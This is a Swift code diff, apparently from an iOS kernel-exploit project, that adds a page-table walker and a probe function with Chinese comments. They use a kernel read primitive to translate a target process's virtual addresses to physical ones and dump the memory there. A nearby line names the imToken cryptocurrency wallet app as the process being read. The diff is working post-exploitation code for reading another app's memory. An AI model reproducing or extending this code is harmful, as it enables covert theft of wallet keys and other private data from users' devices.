@@ -100,6 +100,62 @@ enum HZMem {
         return -1
     }
 
+    static func k64(_ a: UInt64) -> UInt64 {
+        var v: UInt64 = 0
+        _ = krw_kreadbuf(a, &v, 8)
+        return v
+    }
+
+    /// 16KB 粒度三级页表遍历（L1@36, L2@25, L3@14）。pte = ent & 0x0000FFFFFFFFC000；VA->PA
+    static func translateVA(_ va: UInt64, tte: UInt64, K: UInt64, log: (String) -> Void) -> UInt64 {
+        var table = tte
+        let shifts: [UInt64] = [36, 25, 14]
+        for (i, sh) in shifts.enumerated() {
+            let idx = (va >> sh) & 0x7FF
+            let entAddr = table + idx * 8
+            var ent: UInt64 = 0
+            if krw_kreadbuf(entAddr, &ent, 8) != 0 {
+                log("HZMem: transl L\(i + 1) idx=\(idx) entAddr=0x\(String(format: "%016llx", entAddr)) read FAIL")
+                return 0
+            }
+            let type = ent & 0x3
+            log("HZMem: transl L\(i + 1) idx=\(idx) entAddr=0x\(String(format: "%016llx", entAddr)) ent=0x\(String(format: "%016llx", ent)) type=\(type)")
+            if type == 0 { return 0 }
+            if type == 1 {
+                if i == 0 { return (ent & 0x0000FFFFC0000000) | (va & 0x3FFFFFFF) }
+                if i == 1 { return (ent & 0x0000FFFFFFE00000) | (va & 0x1FFFFFF) }
+                return 0
+            }
+            if type != 3 { return 0 }
+            let pa = ent & 0x0000FFFFFFFFC000
+            if i == shifts.count - 1 { return pa | (va & 0x3FFF) }
+            table = pa + K
+        }
+        return 0
+    }
+
+    /// 从 map+0x58 取 pmap（tte/ttep），K = tte - ttep，翻译 va 并读回页首 32 字节
+    static func probeTranslate(map: UInt64, label: String, va: UInt64, log: (String) -> Void) {
+        var raw: UInt64 = 0
+        if krw_kreadbuf(map + 0x58, &raw, 8) != 0 { log("HZMem: transl \(label): read map+0x58 fail"); return }
+        let pmap = RCDemoPointerForAccess(raw)
+        if pmap == 0 || !RCDemoKernelPointer(pmap) { log("HZMem: transl \(label): bad pmap"); return }
+        var tte: UInt64 = 0, ttep: UInt64 = 0
+        _ = krw_kreadbuf(pmap + 0x0, &tte, 8)
+        _ = krw_kreadbuf(pmap + 0x8, &ttep, 8)
+        let K = tte &- ttep
+        log(String(format: "HZMem: transl %@ pmap=0x%016llx tte=0x%016llx ttep=0x%016llx K=0x%016llx va=0x%016llx", label, pmap, tte, ttep, K, va))
+        let pa = translateVA(va, tte: tte, K: K, log: log)
+        log(String(format: "HZMem: transl %@ va=0x%016llx -> pa=0x%016llx", label, va, pa))
+        if pa != 0 {
+            var buf = [UInt8](repeating: 0, count: 32)
+            let rc = krw_kreadbuf(pa + K, &buf, 32)
+            let hex = buf.map { String(format: "%02x", $0) }.joined()
+            let asc = String(bytes: buf.map { ($0 >= 0x20 && $0 < 0x7f) ? $0 : UInt8(0x2e) }, encoding: .ascii) ?? ""
+            log("HZMem: transl \(label) content rc=\(rc) hex=\(hex) ascii=[\(asc)]")
+        }
+    }
+
     /// vm_map 里的内核指针候选（找 pmap）：对 map+off 处解出的指针 dump 前 10 个 qword
     static func probePmapCandidates(map: UInt64, label: String, log: (String) -> Void) {
         for off in [0x28, 0x48, 0x50, 0x58] {
@@ -140,6 +196,7 @@ enum HZMem {
             cur = n
         }
         probePmapCandidates(map: map, label: label, log: log)
+        probeTranslate(map: map, label: label, va: s, log: log)
     }
 
     /// 只读：imToken pid → proc → proc_ro → task → vm_map → 头部 / 条目
